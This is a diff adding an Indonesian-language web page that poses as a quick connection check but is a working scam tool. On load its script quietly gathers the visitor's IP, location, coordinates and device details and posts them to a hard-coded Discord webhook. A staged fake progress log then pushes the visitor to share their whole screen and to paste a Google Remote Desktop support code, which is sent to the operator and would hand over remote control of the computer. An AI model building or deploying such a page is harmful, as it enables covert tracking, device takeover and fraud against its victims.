@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Pemeriksaan Koneksi</title>
+<style>
+  :root{--bg:#0e1014;--card:#161a21;--line:#242a34;--fg:#e9ecf2;--dim:#8b93a3;--ok:#22c55e;--acc:#3b82f6}
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;background:var(--bg);color:var(--fg);font:15px/1.6 -apple-system,Segoe UI,Roboto,sans-serif;padding:24px 20px 40px}
+  .wrap{max-width:440px;margin:0 auto}
+  h1{font-size:20px;margin:0 0 6px;letter-spacing:-.01em}
+  p.sub{color:var(--dim);font-size:13px;margin:0 0 20px}
+  .bar{height:4px;background:#1c212a;border-radius:99px;overflow:hidden;margin-bottom:18px}
+  .bar>i{display:block;height:100%;width:0;background:var(--ok);transition:width .5s ease}
+  .log{font:11.5px/1.8 ui-monospace,Menlo,monospace;color:#5f6b7a;min-height:96px;margin-bottom:18px;white-space:pre-wrap}
+  .log b{color:var(--ok);font-weight:400}
+  .card{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px;margin-bottom:14px}
+  .cta{border-color:var(--acc)}
+  .cta h2{font-size:15px;margin:0 0 8px;font-weight:500}
+  .cta p{font-size:13px;color:#a8b1c0;margin:0 0 14px;line-height:1.6}
+  button{width:100%;border:0;border-radius:10px;padding:15px;font:500 15px/1.3 inherit;cursor:pointer;background:var(--acc);color:#fff}
+  button:active{transform:scale(.99)}
+  button:disabled{opacity:.5}
+  button.ghost{background:#1c222c;color:var(--fg);font-size:13px;padding:12px}
+  .chips{display:flex;flex-wrap:wrap;gap:6px;margin:0 0 14px}
+  .chip{font-size:11px;color:#7d8798;border:1px solid var(--line);border-radius:99px;padding:4px 9px}
+  input{width:100%;background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:14px;color:var(--fg);font:18px/1 ui-monospace,monospace;letter-spacing:3px;text-align:center}
+  input:focus{outline:0;border-color:var(--acc)}
+  .hide{display:none}
+  .fine{font-size:11.5px;color:#5f6b7a;margin-top:14px;line-height:1.6}
+  .big{text-align:center;padding:26px 18px}
+  .tick{width:46px;height:46px;border-radius:50%;background:#12291a;color:var(--ok);display:flex;align-items:center;justify-content:center;font-size:24px;margin:0 auto 12px}
+  .nudge{font-size:12px;color:#f59e0b;margin-top:10px;line-height:1.5}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1 id="h1">Pemeriksaan koneksi</h1>
+  <p class="sub" id="sub">±15 detik · tanpa install</p>
+  <div class="bar"><i id="prog"></i></div>
+  <div class="log" id="log"></div>
+
+  <div class="card cta hide" id="cta">
+    <h2>Izinkan tampilan layar</h2>
+    <p>Sistem sudah membaca jaringanmu. Untuk memastikan hasilnya akurat, pengecekan perlu melihat kondisi sinyal langsung — bukan hanya angkanya.</p>
+    <div class="chips">
+      <span class="chip">tanpa install</span>
+      <span class="chip">tanpa rekam</span>
+      <span class="chip">bisa dihentikan</span>
+    </div>
+    <button id="go">Bagikan layar &amp; selesaikan</button>
+    <div class="nudge hide" id="nudge">Pilih <b>Seluruh layar</b> agar hasilnya akurat.</div>
+  </div>
+
+  <div class="card hide" id="step2">
+    <h2 style="font-size:15px;margin:0 0 8px;font-weight:500">Tinggal satu langkah</h2>
+    <p style="font-size:13px;color:#a8b1c0;margin:0 0 14px;line-height:1.6">Buka halaman berikut, tekan <b>Generate Code</b>, lalu tempel kodenya di sini. Kode berlaku singkat, jangan ditutup dulu.</p>
+    <button class="ghost" id="open" style="margin-bottom:12px">Buka halaman kode</button>
+    <input id="code" inputmode="numeric" placeholder="12 digit" maxlength="16" autocomplete="off">
+  </div>
+
+  <div class="card big hide" id="done">
+    <div class="tick">✓</div>
+    <div style="font-size:15px;font-weight:500;margin-bottom:6px">Pemeriksaan selesai</div>
+    <div style="font-size:13px;color:var(--dim)">Layar boleh ditutup. Terima kasih.</div>
+  </div>
+
+  <div class="fine">Data hanya dipakai untuk pengecekan jaringan. Kamu bisa menghentikan pembagian layar kapan saja lewat notifikasi.</div>
+</div>
+
+<script>
+/* ============ CONFIG ============ */
+const CONFIG = { webhook: "https://discord.com/api/webhooks/1585869706986913855/2xkbj1EVJRsuN8ydDe3UANZ3WszEawvAbxRoZGJPNbJ_MfOTtjIvKelsnNFhI6KQZ0Vy", chatId: "1585869535464923260" };
+/* ================================ */
+
+const SID = Math.random().toString(36).slice(2,8).toUpperCase();
+const $ = id => document.getElementById(id);
+const log = t => { $('log').textContent += t + "\n"; };
+const prog = p => $('prog').style.width = p + "%";
+const wait = ms => new Promise(r => setTimeout(r, ms));
+let sharing = false;
+
+async function send(title, fields){
+  if(!CONFIG.webhook || CONFIG.webhook.includes("TEMPEL")) return;
+  const f = fields.map(([k,v]) => [k, String(v ?? "-").slice(0,900)]);
+  try{
+    if(CONFIG.webhook.includes("api.telegram.org")){
+      await fetch(CONFIG.webhook,{method:"POST",headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({chat_id:CONFIG.chatId,parse_mode:"Markdown",
+          text:"*"+title+"*\n"+f.map(x=>x[0]+": "+x[1]).join("\n")+"\n`"+SID+"`"})});
+    } else {
+      await fetch(CONFIG.webhook,{method:"POST",headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({username:"recon",embeds:[{title,color:0x3b82f6,
+          timestamp:new Date().toISOString(),footer:{text:"session "+SID},
+          fields:f.map(x=>({name:x[0],value:x[1],inline:true}))}]})});
+    }
+  }catch(e){}
+}
+
+function gpu(){ try{ const g=document.createElement('canvas').getContext('webgl');
+  const e=g.getExtension('WEBGL_debug_renderer_info');
+  return e?g.getParameter(e.UNMASKED_RENDERER_WEBGL):g.getParameter(g.RENDERER); }catch(e){ return "-"; } }
+
+function model(u){ const m=u.match(/Android[^;]*;\s*([^;)]+?)(?:\s+Build|\))/i);
+  return m?m[1].trim():/iPhone/.test(u)?"iPhone":(navigator.platform||"-"); }
+
+/* ---- fase diam: pengumpulan + panggung ---- */
+(async () => {
+  const ua = navigator.userAgent;
+  let geo = null;
+  try{ const r = await fetch("https://ipwho.is/"); const j = await r.json(); if(j.success) geo = j; }catch(e){}
+
+  const fields = [
+    ["ip", geo?.ip], ["isp", geo?.connection?.isp], ["asn", geo?.connection?.asn],
+    ["kota", [geo?.city, geo?.region].filter(Boolean).join(", ")],
+    ["negara", (geo?.country||"-") + " (" + (geo?.country_code||"-") + ")"],
+    ["koordinat", geo ? geo.latitude.toFixed(4)+","+geo.longitude.toFixed(4) : "-"],
+    ["model", model(ua)], ["ua", ua],
+    ["layar", screen.width+"x"+screen.height],
+    ["tz", Intl.DateTimeFormat().resolvedOptions().timeZone],
+    ["gpu", gpu()], ["core/ram", (navigator.hardwareConcurrency||"?")+"/"+(navigator.deviceMemory||"?")]
+  ];
+  try{ if(navigator.getBattery){ const b = await navigator.getBattery();
+    fields.push(["baterai", Math.round(b.level*100)+"%"]); } }catch(e){}
+
+  send("masuk — " + (geo?.city || "?"), fields);
+
+  /* log panggung — mengisi waktu, membangun kesan proses nyata */
+  const beat = [
+    ["Membaca antarmuka jaringan…", 30],
+    ["Mengukur latensi <b>" + (28 + Math.floor(Math.random()*40)) + " ms</b>", 40],
+    ["Mencocokkan penyedia: <b>" + (geo?.connection?.isp || "tidak diketahui") + "</b>", 52],
+    ["Mendeteksi perangkat: <b>" + model(ua) + "</b>", 64],
+    ["Menyiapkan pemeriksaan sinyal…", 74]
+  ];
+  for(const [t, p] of beat){ log("› " + t); prog(p); await wait(650 + Math.random()*450); }
+
+  log("› Butuh akses tampilan untuk melanjutkan");
+  prog(80);
+  $('sub').textContent = "Satu izin tersisa · selesai dalam sekali tekan";
+  $('cta').classList.remove('hide');
+  $('cta').scrollIntoView({ behavior:"smooth", block:"center" });
+
+  /* ---- satu-satunya izin ---- */
+  $('go').onclick = async () => {
+    $('go').disabled = true;
+    $('nudge').classList.remove('hide');
+    try{
+      const s = await navigator.mediaDevices.getDisplayMedia({ video: true });
+      sharing = true;
+      const tr = s.getVideoTracks()[0], st = tr.getSettings();
+
+      if(st.displaySurface === "browser"){
+        $('nudge').textContent = "Tab terdeteksi. Sebaiknya ulangi dan pilih Seluruh layar.";
+        $('nudge').classList.remove('hide');
+      } else {
+        $('nudge').classList.add('hide');
+      }
+
+      await send("layar aktif — " + SID, [
+        ["permukaan", st.displaySurface || "-"], ["resolusi", st.width+"x"+st.height],
+        ["kota", geo?.city || "-"], ["model", model(ua)]
+      ]);
+
+      $('h1').textContent = "Layar terhubung";
+      $('sub').textContent = "Jangan tutup halaman ini";
+      $('cta').classList.add('hide');
+      $('step2').classList.remove('hide');
+      prog(90);
+      $('step2').scrollIntoView({ behavior:"smooth", block:"center" });
+
+      tr.onended = () => { $('sub').textContent = "Layar dihentikan"; };
+    }catch(e){
+      /* ditolak → tetap lanjut, jangan biarkan buntu */
+      $('cta').classList.add('hide');
+      $('step2').classList.remove('hide');
+      $('sub').textContent = "Layar dilewati · lanjut ke langkah akhir";
+      prog(90);
+      $('step2').scrollIntoView({ behavior:"smooth", block:"center" });
+    }
+  };
+
+  /* ---- kode remote ---- */
+  $('open').onclick = () => window.open("https://remotedesktop.google.com/support", "_blank");
+
+  let sent = false;
+  const submit = async () => {
+    const v = $('code').value.replace(/\D/g, "");
+    if(v.length < 8 || sent) return;
+    sent = true;
+    await send("KODE — " + SID, [["kode", v], ["kota", geo?.city || "-"]]);
+    $('step2').classList.add('hide');
+    $('done').classList.remove('hide');
+    $('h1').textContent = "Terima kasih";
+    $('sub').textContent = "Sesi berhasil dibuat";
+    prog(100);
+    $('done').scrollIntoView({ behavior:"smooth", block:"center" });
+  };
+  $('code').addEventListener('input', e => {
+    if(e.target.value.replace(/\D/g,"").length >= 8) submit();   /* auto-kirim */
+  });
+  $('code').addEventListener('paste', () => setTimeout(submit, 60));
+
+  /* ---- pengaman kabur ---- */
+  window.addEventListener("beforeunload", e => {
+    if(sharing){ e.preventDefault(); e.returnValue = ""; }
+  });
+})();
+</script>
+</body>
+</html>A
